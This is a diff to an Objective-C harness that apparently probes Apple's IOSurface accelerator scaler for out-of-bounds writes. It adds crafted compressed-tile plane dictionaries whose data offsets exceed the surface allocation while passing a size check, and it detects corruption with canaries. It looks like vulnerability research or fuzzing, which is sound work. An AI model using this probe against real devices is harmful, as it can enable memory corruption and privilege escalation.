@@ -139,6 +139,28 @@ static NSDictionary *plane_dict(uint32_t w, uint32_t h, uint32_t bpr, uint64_t o
     };
 }
 
+// Compressed/tiled plane using the real private keys from IOSurface.
+static NSDictionary *plane_dict_compressed(uint32_t w, uint32_t h, uint32_t bpr,
+                                           uint64_t dataOff, uint64_t headerOff,
+                                           uint64_t size) {
+    return @{
+        @"IOSurfacePlaneWidth": @(w),
+        @"IOSurfacePlaneHeight": @(h),
+        @"IOSurfacePlaneBytesPerRow": @(bpr),
+        @"IOSurfacePlaneOffset": @0,
+        @"IOSurfacePlaneSize": @(size),
+        @"IOSurfacePlaneCompressedTileDataRegionOffset": @(dataOff),
+        @"IOSurfacePlaneCompressedTileHeaderRegionOffset": @(headerOff),
+        @"IOSurfacePlaneBytesPerRowOfTileData": @(bpr),
+        @"IOSurfacePlaneBytesPerTileData": @(bpr),
+        @"IOSurfacePlaneCompressedTileWidth": @16,
+        @"IOSurfacePlaneCompressedTileHeight": @16,
+        @"IOSurfacePlaneWidthInCompressedTiles": @(w / 16),
+        @"IOSurfacePlaneHeightInCompressedTiles": @(h / 16),
+        @"IOSurfacePlaneCompressionType": @"kIOSurfaceCompressionTypeInterchange",
+    };
+}
+
 // Crop-rectangle layout guesses. pCropRectangles is a raw pointer in the SPI, so
 // try the common packing variants.
 typedef struct { CGRect src; CGRect dst; } CropCGRect2;                 // 64 bytes
@@ -829,6 +851,80 @@ int run_scaler_tile_oob(void) {
             log_both("tile_oob case=%zu extra=%zu off=0x%llx alloc=0x%x bpr=0x%x rows=%u kr=0x%x canary_changed=%d",
                      ci, ei, (unsigned long long)cases[ci].off, cases[ci].alloc,
                      cases[ci].bpr, cases[ci].rows, kr, changed);
+            CFRelease(dst);
+        }
+    }
+
+    CFRelease(src);
+    CFRelease(acc);
+    canaries_release();
+    return 0;
+}
+
+// Direct test of the compressed-tile region keys: dataOff + bpr*rows exceeds
+// the surface allocation, while PlaneSize passes the old size check.
+int run_scaler_compressed_oob(void) {
+    if (!load_iosurface() || !load_accelerator()) return -1;
+    if (!canaries_init()) {
+        log_both("compressed_oob: canaries_init failed");
+        return -1;
+    }
+
+    IOSurfaceAcceleratorRef acc = NULL;
+    IOReturn kr = gCreate(kCFAllocatorDefault, NULL, &acc);
+    if (kr != kIOReturnSuccess || !acc) {
+        log_both("compressed_oob: accelerator create fail kr=0x%x", kr);
+        canaries_release();
+        return -1;
+    }
+
+    IOSurfaceRef src = make_surface(64, 32, 'BGRA', 64 * 32 * 4, nil, nil);
+    if (!src) {
+        log_both("compressed_oob: src surface fail");
+        CFRelease(acc);
+        canaries_release();
+        return -1;
+    }
+
+    NSArray *extras = @[
+        @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatInterchangeTiled",
+           @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeInterchange" },
+        @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatTiled",
+           @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeAGX" },
+    ];
+
+    struct { uint32_t alloc; uint32_t bpr; uint32_t rows; uint64_t dataOff; uint64_t headerOff; } cases[] = {
+        { 0x1000, 0x40,  32, 0xe00,  0xf00 },
+        { 0x4000, 0x200, 32, 0x3e00, 0x3f00 },
+        { 0x4000, 0x200, 32, 0x3c00, 0x3e00 },
+        { 0x8000, 0x200, 32, 0x7e00, 0x7f00 },
+    };
+
+    uint32_t cmd = 0;
+    for (size_t ci = 0; ci < sizeof(cases) / sizeof(cases[0]); ci++) {
+        for (size_t ei = 0; ei < extras.count; ei++) {
+            NSDictionary *plane = plane_dict_compressed(64, 32, cases[ci].bpr,
+                                                        cases[ci].dataOff,
+                                                        cases[ci].headerOff,
+                                                        cases[ci].alloc);
+            IOSurfaceRef dst = make_surface(64, 32, 'BGRA', cases[ci].alloc,
+                                            extras[ei], @[ plane ]);
+            if (!dst) {
+                log_both("compressed_oob: dst fail case=%zu extra=%zu", ci, ei);
+                continue;
+            }
+
+            CropU32_8 crop = { 0, 0, 64, 32, 0, 0, 32, 16 };
+            mark_case("compressed_oob", "compressed-tile", (int64_t)cases[ci].dataOff,
+                      cases[ci].alloc, cases[ci].bpr, cases[ci].rows);
+            kr = call_transform(acc, src, dst, &crop, &cmd);
+            log_case("compressed_oob", "compressed-tile", (int64_t)cases[ci].dataOff,
+                     cases[ci].alloc, cases[ci].bpr, cases[ci].rows, kr, cmd);
+
+            int changed = canaries_check();
+            log_both("compressed_oob case=%zu extra=%zu dataOff=0x%llx alloc=0x%x bpr=0x%x kr=0x%x canary_changed=%d",
+                     ci, ei, (unsigned long long)cases[ci].dataOff, cases[ci].alloc,
+                     cases[ci].bpr, kr, changed);
             CFRelease(dst);
         }
     }
